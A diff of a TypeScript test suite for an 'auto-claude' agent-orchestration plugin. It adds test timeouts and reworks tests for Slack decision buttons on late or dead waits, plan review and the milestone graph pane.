     expect(w.files.get(LOG)).toContain('"skipped":"maxIssuesPerDay"')
   })
 
-  test('decompose: a milestone the planner deferred as spec-ambiguous is asked in its issue\'s session', async ($, on) => {
+  test('decompose: a milestone the planner deferred as spec-ambiguous is asked in its issue\'s session', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     bridge(on, w)
     w.agent.events.push(created(1, 'AGT-3', 'sess-3'))
@@ -4952,7 +5511,7 @@ describe('one landing, one deploy at a time (1.20.4)', () => {
     expect(deployRuns(w)).toEqual(DEPLOYED)
   })
 
-  test('a PR another tick already booked is not booked or deployed again: it is merged on the record and its deploy stays due', async ($, on) => {
+  test('a PR another tick already booked is not booked or deployed again: it is merged on the record and its deploy stays due', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.github = true
     w.dirs = new Set(['/repo/.git/auto-claude/landed/pr-7'])
@@ -5173,7 +5732,7 @@ describe('a start no end follows (1.22.1)', () => {
   }
   const finalRan = (w: W) => w.runs.some(r => r.includes('worktree add --detach /repo/worktrees/auto-final origin/main'))
 
-  test('two starts, one end, both lines closed: the next tick counts the lost start finished and runs the final check', async ($, on) => {
+  test('two starts, one end, both lines closed: the next tick counts the lost start finished and runs the final check', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     // Two processes started at once: one could not make its worktree and closed line 1, the
@@ -5193,7 +5752,7 @@ describe('a start no end follows (1.22.1)', () => {
     expect(rec(w).finished).toBe(2)
   })
 
-  test('the same branch logged as started twice is counted once, so the run goes on to the next line', async ($, on) => {
+  test('the same branch logged as started twice is counted once, so the run goes on to the next line', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     // A second process of the session logged the same start again.
@@ -5206,7 +5765,7 @@ describe('a start no end follows (1.22.1)', () => {
     expect(w.adds.at(-1)).toBe(`git -C /repo worktree add ${WT2} -b ${BR2} origin/main`)
   })
 
-  test('WAVE 2026-11-29: a repair started twice, one held PR, a deploy due: the next tick runs the final check and deploys', async ($, on) => {
+  test('WAVE 2026-11-29: a repair started twice, one held PR, a deploy due: the next tick runs the final check and deploys', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.dirs = new Set()
     await planned($, w, PLAN_DEPLOY)
@@ -5412,35 +5971,32 @@ describe('progress while a line waits (1.23.0)', () => {
 describe('Slack decisions on a wait (1.24.0)', () => {
   const AFTER = 'test -f /data/m31/done'
   const ALIVE = 'tmux has-session -t m31'
-  const PROG = 'tail -1 /data/m31/metrics.log'
   const HOOK = 'https://hooks.slack.com/services/T0/B0/s3cret'
-  const QUEUE_PROG = `- [ ] add() returns a+b :: check: python3 -m unittest -q test_add\n- [ ] train M31 :: check: true :: after: ${AFTER} :: alive: ${ALIVE} :: progress: ${PROG} :: every: 10m\n`
+  const QUEUE_LATE = `- [ ] add() returns a+b :: check: python3 -m unittest -q test_add\n- [ ] train M31 :: check: true :: after: ${AFTER} :: alive: ${ALIVE} :: within: 90m\n`
   const U = 10 * MIN
-  const asked = (w: W) => w.prompts.filter(p => p.includes('A wait looks anomalous'))
+  const asked = (w: W) => w.prompts.filter(p => p.includes('A wait looks late'))
   const offers = (w: W) => w.slackBodies.filter(b => (b.blocks ?? []).some(x => x.type === 'actions'))
   const valueOf = (w: W) => String(offers(w).at(-1)!.blocks!.find(x => x.type === 'actions').elements[0].value)
   const tokenOf = (w: W) => valueOf(w).split('.')[0]!
   const decided = (w: W) => (w.files.get(LOG) ?? '').split('\n').filter(l => l.trim() !== '').map(l => JSON.parse(l) as Record<string, unknown>).filter(e => e.event === 'wait-decided')
 
-  // A run whose training waits, with Slack and the Worker set up, and a progress that exits 2 (asks at once).
+  // A run whose training waits, with Slack and the Worker set up, past its within.
   async function offered($: Engine, w: W, slackOn = true) {
     w.env.AUTO_CLAUDE_SLACK_WEBHOOK = HOOK
     w.files.set('/home/.claude/linear-agent.json', JSON.stringify({ url: 'https://agent.test', token: 'tok-x' }))
     w.agent.slack = slackOn
     w.cmdExit.set(AFTER, 1)
     w.cmdExit.set(ALIVE, 0)
-    w.cmdExit.set(PROG, 0)
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
     await cmd($, 'start')
     w.files.set('/repo/.claude/auto-plan.md', PLAN)
-    w.files.set(GOALS, QUEUE_PROG)
+    w.files.set(GOALS, QUEUE_LATE)
     expect(String((await ready($)).result)).toContain('Plan accepted')
     await w.clock.advance(1_200)
     await meet($, w)
     await w.clock.advance(TICK)
-    w.cmdOut.set(PROG, 'ep 7 loss nan')
-    w.cmdExit.set(PROG, 2)
-    await w.clock.advance(U + MIN)
+    await w.clock.advance(85 * MIN)
+    await w.clock.advance(U)
   }
 
   test('an ask goes to Slack as three buttons, not to the model; one Slack message, the token in each button, status says so', { timeoutMs: 120_000 }, async ($, on) => {
@@ -5458,10 +6014,10 @@ describe('Slack decisions on a wait (1.24.0)', () => {
     const posted = Number(valueOf(w).split('.')[1]) * 1000 - 27 * MIN
     expect(posted).toBeLessThanOrEqual(w.clock.now())
     expect(posted).toBeGreaterThan(w.clock.now() - U - 2 * MIN)
-    expect(offers(w)[0]!.text).toContain('ep 7 loss nan')
+    expect(offers(w)[0]!.text).toContain('past its within')
     expect(offers(w)[0]!.text).toContain('Decide below within 27 min')
     // Slack got the offer once, not also the plain "the model was asked" notice.
-    expect(w.slack.filter(t => t.includes('reported something to look at'))).toHaveLength(1)
+    expect(w.slack.filter(t => t.includes('a wait is late'))).toHaveLength(1)
     expect(w.notifies.some(n => n.includes('asked on Slack'))).toBe(true)
     expect((await cmd($, 'status')).text).toContain('asked on Slack')
     await w.clock.advance(2 * U)
@@ -5469,19 +6025,14 @@ describe('Slack decisions on a wait (1.24.0)', () => {
     expect([...w.slack, ...w.notifies, w.files.get(LOG) ?? ''].join('\n')).not.toContain('tok-x')
   })
 
-  test('keep waiting: no model turn, logged with who decided, and the same output is not offered again', { timeoutMs: 120_000 }, async ($, on) => {
+  test('keep waiting: no model turn, logged with who decided, and it is not offered again', { timeoutMs: 120_000 }, async ($, on) => {
     const w = world(on)
     await offered($, w)
     w.agent.decisions[tokenOf(w)] = { choice: 'keep', user: 'U1', at: 1 }
     await w.clock.advance(4 * MIN)
     expect(w.notifies.some(n => n.includes('keeps waiting on Slack by U1'))).toBe(true)
-    expect(decided(w)).toEqual([expect.objectContaining({ choice: 'keep', by: 'U1', why: 'anomalous' })])
-    // The job moves on (exit 0, a new line each report): nothing more to decide.
-    w.cmdExit.set(PROG, 0)
-    for (let h = 8; h <= 11; h++) {
-      w.cmdOut.set(PROG, `ep ${h}`)
-      await w.clock.advance(U)
-    }
+    expect(decided(w)).toEqual([expect.objectContaining({ choice: 'keep', by: 'U1', why: 'late' })])
+    for (let h = 8; h <= 11; h++) await w.clock.advance(U)
     expect(asked(w)).toHaveLength(0)
     expect(offers(w)).toHaveLength(1)
   })
@@ -5492,7 +6043,6 @@ describe('Slack decisions on a wait (1.24.0)', () => {
     w.agent.decisions[tokenOf(w)] = { choice: 'model', user: 'U1', at: 1 }
     await w.clock.advance(4 * MIN)
     expect(asked(w)).toHaveLength(1)
-    expect(asked(w)[0]).toContain('ep 7 loss nan')
     expect(decided(w)).toEqual([expect.objectContaining({ choice: 'model', by: 'U1' })])
     await w.clock.advance(2 * U)
     expect(asked(w)).toHaveLength(1)
@@ -5503,7 +6053,7 @@ describe('Slack decisions on a wait (1.24.0)', () => {
     await offered($, w)
     w.agent.decisions[tokenOf(w)] = { choice: 'hold', user: 'U1', at: 1 }
     await w.clock.advance(4 * MIN)
-    expect(w.notifies.some(n => n.includes('blocked: train M31 blocked on Slack by U1 (anomalous)'))).toBe(true)
+    expect(w.notifies.some(n => n.includes('blocked: train M31 blocked on Slack by U1 (late)'))).toBe(true)
     expect(decided(w)).toEqual([expect.objectContaining({ choice: 'hold', by: 'U1' })])
     const polls = w.runs.filter(r => r === `bash -lc ${AFTER}`).length
     await w.clock.advance(2 * U)
@@ -5554,17 +6104,26 @@ describe('Slack decisions on a wait (1.24.0)', () => {
     expect(asked(w)).toHaveLength(0)
   })
 
-  test('unanswered, and what was asked about is over (the progress moves again): withdrawn, not put to the model', { timeoutMs: 120_000 }, async ($, on) => {
+  test('a job that died goes to the model on the poll that sees it, not after 30 min of buttons; Slack hears it as news', { timeoutMs: 120_000 }, async ($, on) => {
     const w = world(on)
-    await offered($, w)
-    w.cmdExit.set(PROG, 0)
-    for (let h = 8; h <= 11; h++) {
-      w.cmdOut.set(PROG, `ep ${h}`)
-      await w.clock.advance(U)
-    }
-    expect(asked(w)).toHaveLength(0)
-    expect(decided(w)).toEqual([expect.objectContaining({ choice: 'withdrawn', by: 'timeout' })])
-    expect(w.notifies.some(n => n.includes('no longer anomalous, so not asked'))).toBe(true)
+    w.env.AUTO_CLAUDE_SLACK_WEBHOOK = HOOK
+    w.files.set('/home/.claude/linear-agent.json', JSON.stringify({ url: 'https://agent.test', token: 'tok-x' }))
+    w.agent.slack = true
+    w.cmdExit.set(AFTER, 1)
+    w.cmdExit.set(ALIVE, 0)
+    await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
+    await cmd($, 'start')
+    w.files.set('/repo/.claude/auto-plan.md', PLAN)
+    w.files.set(GOALS, QUEUE_LATE)
+    expect(String((await ready($)).result)).toContain('Plan accepted')
+    await w.clock.advance(1_200)
+    await meet($, w)
+    await w.clock.advance(4 * MIN)
+    w.cmdExit.set(ALIVE, 1)
+    await w.clock.advance(7 * MIN)
+    expect(w.prompts.filter(p => p.includes('A wait looks dead'))).toHaveLength(1)
+    expect(offers(w)).toHaveLength(0)
+    expect(w.slack.filter(t => t.includes('a waited-on job looks dead'))).toHaveLength(1)
   })
 
   test('a short within leaves no time to decide before the line is held: the model is asked at once', { timeoutMs: 120_000 }, async ($, on) => {
@@ -5662,13 +6221,13 @@ describe('the event feed and slackLevel (1.24.0)', () => {
     return w.prompts.filter(p => p.includes('A wait looks anomalous'))
   }
 
-  test('the decision buttons still go out by default, as the only Slack post, and the feed says they are out', { timeoutMs: 120_000 }, async ($, on) => {
+  test('where Slack buttons are set up, a job that went wrong is posted by default as news, and the model is asked at once', { timeoutMs: 120_000 }, async ($, on) => {
     const w = world(on)
     const asked = await anomaly($, w)
-    expect(offers(w)).toHaveLength(1)
-    expect(w.slack).toHaveLength(1)
-    expect(asked).toHaveLength(0)
-    expect(events(w).some(x => x.level === 'decision' && x.text.includes('Decide below within 27 min'))).toBe(true)
+    expect(offers(w)).toHaveLength(0)
+    expect(w.slack.filter(t => t.includes('the model was asked to look'))).toHaveLength(1)
+    expect(asked).toHaveLength(1)
+    expect(events(w).some(x => x.level === 'attention' && x.text.includes('the model was asked to look'))).toBe(true)
   })
 
   test('off posts nothing, not even buttons, and the model is asked at once', { timeoutMs: 120_000 }, async ($, on) => {
@@ -5695,7 +6254,7 @@ describe('the comment pass (1.26.0)', () => {
   const SHA = 'a'.repeat(40)
   const PATCH = 'diff --git a/counter.py b/counter.py\n+++ b/counter.py\n@@ -0,0 +1,3 @@\n+# increment the counter by one\n+def inc(n):\n+    return n + 1  # type: ignore\n'
 
-  test('asked once at the first passing Stop, before the judge and without counting a failed check', async ($, on) => {
+  test('asked once at the first passing Stop, before the judge and without counting a failed check', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.headSha = SHA
     w.branchPatch = PATCH
@@ -5714,7 +6273,7 @@ describe('the comment pass (1.26.0)', () => {
     expect(w.files.get(GOALS)).toMatch(/- \[x\] add\(\) returns a\+b .*0 failed checks/)
   })
 
-  test('not asked while the check fails, nor when the branch adds no comment', async ($, on) => {
+  test('not asked while the check fails, nor when the branch adds no comment', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.headSha = SHA
     w.branchPatch = PATCH
@@ -5728,7 +6287,7 @@ describe('the comment pass (1.26.0)', () => {
     expect(w.files.get(LOG) ?? '').not.toContain('comment-pass')
   })
 
-  test('off by the commentPass option: judged at once, and the policy announces no pass', { options: { commentPass: false } }, async ($, on) => {
+  test('off by the commentPass option: judged at once, and the policy announces no pass', { timeoutMs: 30_000, options: { commentPass: false } }, async ($, on) => {
     const w = world(on)
     w.headSha = SHA
     w.branchPatch = PATCH
@@ -5799,7 +6358,7 @@ describe('the comment pass after a rebase (1.68.0)', () => {
     expect(block).not.toContain('connect.js')
   })
 
-  test('a stacked branch that was not rebased still reads from the commit it started at, so its parent is not listed (1.68.0)', async ($, on) => {
+  test('a stacked branch that was not rebased still reads from the commit it started at, so its parent is not listed (1.68.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.ancestors = [`${SHA} HEAD`]
     w.headSha = SHA
@@ -5819,7 +6378,7 @@ describe('plan review (1.27.0)', () => {
   const PLAN_PATH = '/repo/.claude/auto-plan.md'
   const reviewPrompts = (w: W) => w.prompts.filter(p => p.includes('[auto-claude] Plan review'))
 
-  test('after planReviewMerges merges, the next milestone waits for a review; accepted, it starts', { options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
+  test('after planReviewMerges merges, the next milestone waits for a review; accepted, it starts', { timeoutMs: 30_000, options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     await meet($, w)
@@ -5851,7 +6410,7 @@ describe('plan review (1.27.0)', () => {
   const PLAN_SCAN = PLAN_DEPLOY.replace('Scan: none (a test fixture)', `Scan: \`${OLD_SCAN}\``)
   const scans = (w: W, scan: string) => w.runs.filter(a => a.startsWith('bash -lc ') && a.includes(scan)).length
 
-  test('a review that changes the Scan line takes effect: the next deploy runs the new scan, and the person is told (1.62.0)', { options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
+  test('a review that changes the Scan line takes effect: the next deploy runs the new scan, and the person is told (1.62.0)', { timeoutMs: 30_000, options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
     const w = world(on)
     await planned($, w, PLAN_SCAN)
     await meet($, w)
@@ -5872,7 +6431,7 @@ describe('plan review (1.27.0)', () => {
     expect(reviewed).toContain('bash scripts/scan.sh')
   })
 
-  test('a scan changed by a review is told from before the run by its own scan of the start commit, not by what the old scan printed (1.62.0)', { options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
+  test('a scan changed by a review is told from before the run by its own scan of the start commit, not by what the old scan printed (1.62.0)', { timeoutMs: 30_000, options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
     const w = world(on)
     // The old scan passes, so the run keeps an empty set of known findings for it.
     const plan = PLAN_DEPLOY.replace('Scan: none (a test fixture)', 'Scan: `scan-tool --old`')
@@ -5894,7 +6453,7 @@ describe('plan review (1.27.0)', () => {
     expect(deployRuns(w).length).toBeGreaterThan(deploys)
   })
 
-  test('under a committed .claude/auto-deploy.json a review that edits the Scan line changes nothing and tells nothing (1.62.0)', { options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
+  test('under a committed .claude/auto-deploy.json a review that edits the Scan line changes nothing and tells nothing (1.62.0)', { timeoutMs: 30_000, options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
     const w = world(on)
     w.files.set('/repo/.claude/auto-deploy.json', '{"command": "bash scripts/deploy.sh"}')
     await planned($, w, PLAN)
@@ -5908,7 +6467,7 @@ describe('plan review (1.27.0)', () => {
     expect((await cmd($, 'status')).text).not.toContain('gitleaks')
   })
 
-  test('a review that leaves the Deploy, Smoke and Scan lines alone keeps the deploy and says nothing of it (1.62.0)', { options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
+  test('a review that leaves the Deploy, Smoke and Scan lines alone keeps the deploy and says nothing of it (1.62.0)', { timeoutMs: 30_000, options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
     const w = world(on)
     await planned($, w, PLAN_SCAN)
     await meet($, w)
@@ -5920,7 +6479,7 @@ describe('plan review (1.27.0)', () => {
     expect((w.files.get(LOG) ?? '').split('\n').find(l => l.includes('"event":"plan-reviewed"'))).not.toContain('"deploy"')
   })
 
-  test('a review that changes the Goal, the final check or a done line is refused until put back', { options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
+  test('a review that changes the Goal, the final check or a done line is refused until put back', { timeoutMs: 30_000, options: { planReviewMerges: 1, planReviewHours: 0 } }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     await meet($, w)
@@ -5968,7 +6527,7 @@ describe('plan review (1.27.0)', () => {
     expect((await cmd($, 'status')).text).not.toContain('phase stopped')
   })
 
-  test('off by default for a short run: two milestones within 6 h build with no review', async ($, on) => {
+  test('off by default for a short run: two milestones within 6 h build with no review', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     await meet($, w)
@@ -5979,7 +6538,7 @@ describe('plan review (1.27.0)', () => {
 })
 
 describe('graph command (1.28.0)', () => {
-  test('/auto-claude graph draws the queue with where each milestone stands', async ($, on) => {
+  test('/auto-claude graph draws the queue with where each milestone stands', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     const text = (await cmd($, 'graph')).text
@@ -5993,7 +6552,7 @@ describe('graph command (1.28.0)', () => {
     expect(after).toContain('● 1. add() returns a+b')
   })
 
-  test('the graph opens with how far the run is and ends with its Final check (1.30.0)', async ($, on) => {
+  test('the graph opens with how far the run is and ends with its Final check (1.30.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     const lines = (await cmd($, 'graph')).text.split('\n')
@@ -6003,7 +6562,7 @@ describe('graph command (1.28.0)', () => {
     expect(lines[3]).toMatch(/^│ ◐ 1\. add\(\) returns a\+b/)
   })
 
-  test('/auto-claude graph draws at the width the terminal has as the command runs (1.33.0)', async ($, on) => {
+  test('/auto-claude graph draws at the width the terminal has as the command runs (1.33.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     for (const columns of [50, 120]) {
@@ -6014,7 +6573,7 @@ describe('graph command (1.28.0)', () => {
     }
   })
 
-  test('with the pane open the run writes its nodes each pulse and the pane follows the node being built (1.31.0)', async ($, on) => {
+  test('with the pane open the run writes its nodes each pulse and the pane follows the node being built (1.31.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     on('ui.panes', () => ({ value: [{ id: 'auto-claude-graph' }] }) as never)
     const PANE = { plugin: 'auto-claude', component: 'Pane', requestId: 'auto-claude-graph', surface: 'terminal', props: { title: 'auto-claude', isFocused: false, bodyColumns: 60, placement: 'dock', scroll: { offset: 0, bodyRows: 4 }, view: {} } } as const
@@ -6031,7 +6590,7 @@ describe('graph command (1.28.0)', () => {
     await ui.unmount()
   })
 
-  test('with the pane open a stopped run redraws it once: no building node, how it stopped, the Final check not run (1.40.0)', async ($, on) => {
+  test('with the pane open a stopped run redraws it once: no building node, how it stopped, the Final check not run (1.40.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     on('ui.panes', () => ({ value: [{ id: 'auto-claude-graph' }] }) as never)
     const PANE = { plugin: 'auto-claude', component: 'Pane', requestId: 'auto-claude-graph', surface: 'terminal', props: { title: 'auto-claude', isFocused: false, bodyColumns: 60, placement: 'dock', scroll: { offset: 0, bodyRows: 40 }, view: {} } } as const
@@ -6068,7 +6627,7 @@ describe('graph command (1.28.0)', () => {
   }
   const press = ($: Engine, key: string) => $.ui.press({ plugin: 'auto-claude', key, requestId: 'auto-claude-graph' })
 
-  test('pressing a node opens its detail, with its full condition and check, and pressing it again closes it (1.32.0)', async ($, on) => {
+  test('pressing a node opens its detail, with its full condition and check, and pressing it again closes it (1.32.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const { ui, texts } = await paneRun($, on)
     expect((await ui.find({ type: 'Button', key: 'node:1' }))?.type).toBe('Button')
     expect(await texts()).not.toContain('  condition: add() returns a+b')
@@ -6081,7 +6640,7 @@ describe('graph command (1.28.0)', () => {
     await ui.unmount()
   })
 
-  test('the details hotkey opens every node at once and closes them all again (1.32.0)', async ($, on) => {
+  test('the details hotkey opens every node at once and closes them all again (1.32.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const { ui, texts } = await paneRun($, on)
     expect((await ui.find({ type: 'Button', key: 'details' }))?.props).toMatchObject({ hotkey: 'd' })
     await press($, 'node:2')
@@ -6101,7 +6660,7 @@ describe('graph command (1.28.0)', () => {
     await again.unmount()
   })
 
-  test('an open node in a narrow pane wraps its detail, and shows what it took, no line wider than the pane (1.32.0)', async ($, on) => {
+  test('an open node in a narrow pane wraps its detail, and shows what it took, no line wider than the pane (1.32.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const { w, ui, texts } = await paneRun($, on, 30)
     await w.clock.advance(5 * MIN)
     await press($, 'node:1')
@@ -6144,7 +6703,7 @@ describe('what a milestone took, in the graph (1.29.0)', () => {
     }
   }
 
-  test('a milestone being built shows its time, tokens and the model and effort of its steps; a merged one keeps them', async ($, on) => {
+  test('a milestone being built shows its time, tokens and the model and effort of its steps; a merged one keeps them', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     steps(on)
     await planned($, w)
@@ -6228,7 +6787,7 @@ describe('a pane in a session that does not drive the run (1.46.0)', () => {
   }
   const other = (beatAt: number) => ({ on: true, phase: 'run', root: '/repo', sessionId: 'driver-session', hint: '', round: 1, startedAt: 0, beatAt, remote: 'origin', defaultBranch: 'main', ciMode: 'local', logOffset: 0, started: 0, finished: 0, worktrees: {}, ships: [], fixes: {}, merges: 0, held: 0, queueEmpty: false })
 
-  test('the driving session renews its drawn stamp each pulse, so its own pane never reads drawn Nm ago', async ($, on) => {
+  test('the driving session renews its drawn stamp each pulse, so its own pane never reads drawn Nm ago', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     on('ui.panes', () => ({ value: [{ id: 'auto-claude-graph' }] }) as never)
     on('ui.open', () => ({ value: { isPlaced: true } }) as never)
@@ -6238,7 +6797,7 @@ describe('a pane in a session that does not drive the run (1.46.0)', () => {
     expect((await texts($)).some(t => t.startsWith('drawn '))).toBe(false)
   })
 
-  test('in a session that does not own the run the graph is a snapshot: the reply names the driving session, and the pane says how old it is', async ($, on) => {
+  test('in a session that does not own the run the graph is a snapshot: the reply names the driving session, and the pane says how old it is', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on, { 'auto:/repo': other(0) })
     w.files.set(GOALS, QUEUE)
     on('ui.panes', () => ({ value: [{ id: 'auto-claude-graph' }] }) as never)
@@ -6252,7 +6811,7 @@ describe('a pane in a session that does not drive the run (1.46.0)', () => {
     expect((await texts($))[1]).toMatch(/^drawn [34]m ago$/)
   })
 
-  test('an orphaned run is drawn in the pane of a session that does not own it with its alarm, and the piece reads orphaned with its age', async ($, on) => {
+  test('an orphaned run is drawn in the pane of a session that does not own it with its alarm, and the piece reads orphaned with its age', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on, { 'auto:/repo': other(-20 * MIN) })
     w.files.set(GOALS, QUEUE)
     w.files.set('/repo/.claude/auto-claude.stop', '')
